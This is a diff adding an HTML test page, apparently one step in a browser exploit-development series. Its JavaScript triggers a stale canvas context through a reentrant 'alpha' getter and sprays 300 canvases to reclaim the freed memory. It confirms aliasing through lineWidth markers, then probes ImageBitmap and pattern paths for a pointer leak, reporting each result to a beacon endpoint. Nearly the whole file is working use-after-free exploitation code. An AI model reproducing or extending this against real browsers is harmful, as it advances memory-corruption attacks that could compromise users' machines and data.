@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p857 — the snapshot forge: cross-canvas value leak via TWO bitmaps,
+// and the ImageBitmap template channel (createPattern).
+//
+// p856 finding: the bitmap is a SNAPSHOT of the source pixels at
+// creation time — the stale does NOT follow the source. The p857
+// measurement asks the next-order question: when a bitmap is
+// transferred onto ANOTHER canvas, does the DESTINATION ctx follow
+// the bitmap (value cross), and does the snapshot stay self-contained
+// through multiple transfers?
+//
+// Also: createPattern from a bitmap — the pattern object p815 T4
+// measured crossing for plain stops; for a BITMAP pattern the backing
+// goes through a different allocator. If any pattern channel shows a
+// pointer-shaped value, that's the byte-grade unlock.
+
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p857-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function main(){
+  bk('BOOT','snapshot forge / cross-canvas + pattern');
+
+  var c = document.createElement('canvas');
+  c.width = 48; c.height = 1;
+  var stale = null;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {get: function(){
+    stale = c.getContext('2d'); return true;
+  }});
+  c.getContext('bitmaprenderer', opts);
+  if (!stale){ bk('FAIL','no-stale'); return; }
+  var ctxs = [];
+  for (var i = 0; i < 300; i++){
+    var sc = document.createElement('canvas');
+    sc.width = 48; sc.height = 1;
+    var sx = sc.getContext('2d');
+    sx.lineWidth = 9999.99;
+    ctxs.push({canvas: sc, ctx: sx});
+  }
+  var lw1; try{ lw1 = stale.lineWidth; }catch(e){ lw1 = -1; }
+  if (Math.abs(lw1-9999.99)>=0.01){ bk('FAIL','no-reclaim'); return; }
+  for (var i2 = 0; i2 < ctxs.length; i2++) ctxs[i2].ctx.lineWidth = 1000 + i2;
+  var lw2; try{ lw2 = stale.lineWidth; }catch(e){ lw2 = -1; }
+  var idx = Math.round(lw2) - 1000;
+  if (!(idx >= 0 && idx < ctxs.length)){ bk('FAIL','no-alias'); return; }
+  var alias = ctxs[idx].ctx;
+  var aliasCanvas = ctxs[idx].canvas;
+  bk('S1-OK', 'aliasIdx=' + idx);
+
+  // B1: write a UNIQUE pattern on the ALIAS
+  try{ alias.fillStyle = '#102030'; alias.fillRect(0,0,48,1); }catch(e){}
+
+  // B2: bitmap from alias
+  var p1 = createImageBitmap(aliasCanvas);
+  p1.then(function(bm1){
+    try{
+      // B3: transfer INTO a THIRD canvas (a separate one NOT the stale's)
+      var third = document.createElement('canvas');
+      third.width = 48; third.height = 1;
+      var tctx = third.getContext('2d');
+      tctx.drawImage(bm1, 0, 0);
+      var pT = tctx.getImageData(0,0,4,1);
+      var hT = '';
+      for (var q = 0; q < 8; q++) hT += ('0' + pT.data[q].toString(16)).slice(-2);
+      bk('B3', 'third-canvas (drawImage from bitmap): ' + hT);
+
+      // B4: transfer the bitmap onto the STALE — cross-check
+      try{
+        stale.drawImage(bm1, 0, 0);
+        var pS = stale.getImageData(0,0,4,1);
+        var hS = '';
+        for (var qs = 0; qs < 8; qs++) hS += ('0' + pS.data[qs].toString(16)).slice(-2);
+        bk('B4', 'stale-drawImage(bitmap after third-canvas transfer):' + hS);
+        // the bitmap should still carry the snapshot
+      }catch(e){ bk('B4-ERR', String(e).slice(0,60)); }
+
+      // B5: bitmap → createPattern → fillStyle on the alias side
+      try{
+        var pat = alias.createPattern(bm1, 'repeat');
+        alias.fillStyle = pat;
+        alias.fillRect(0,0,48,1);
+        var px5 = alias.getImageData(0,0,4,1);
+        var h5 = '';
+        for (var qs5 = 0; qs5 < 8; qs5++) h5 += ('0' + px5.data[qs5].toString(16)).slice(-2);
+        bk('B5', 'pattern-filled alias pixels: ' + h5);
+        // if pattern fill did NOT change the pixel bytes, the pattern
+        // doesn't apply (or is inert). If it DID, the pattern was
+        // applied from the bitmap SNAPSHOT.
+      }catch(e){ bk('B5-ERR', String(e).slice(0,60)); }
+    }catch(e){ bk('B3-ERR', String(e).slice(0,60)); }
+  }, function(e){ bk('B2-FAIL', String(e).slice(0,60)); });
+
+  // F: a SECOND giveaway — write a NEW pattern on the alias AFTER the
+  // bitmap exists (the bitmap snapshot is inert, so the alias pixels
+  // should show the NEW state — the snapshot didn't absorb it)
+  try{
+    alias.fillStyle = '#d0d5da'; alias.fillRect(0,0,48,1);
+    var pxF = alias.getImageData(0,0,4,1);
+    var hF = '';
+    for (var qF = 0; qF < 8; qF++) hF += ('0' + pxF.data[qF].toString(16)).slice(-2);
+    bk('F', 'alias-pixels after second write: ' + hF + ' (d0d5da expected)');
+  }catch(e){ bk('F-ERR', String(e).slice(0,60)); }
+
+  bk('DONE','snapshot forge sweep dispatched');
+}
+main();
+</script>
+</body>
+</html>
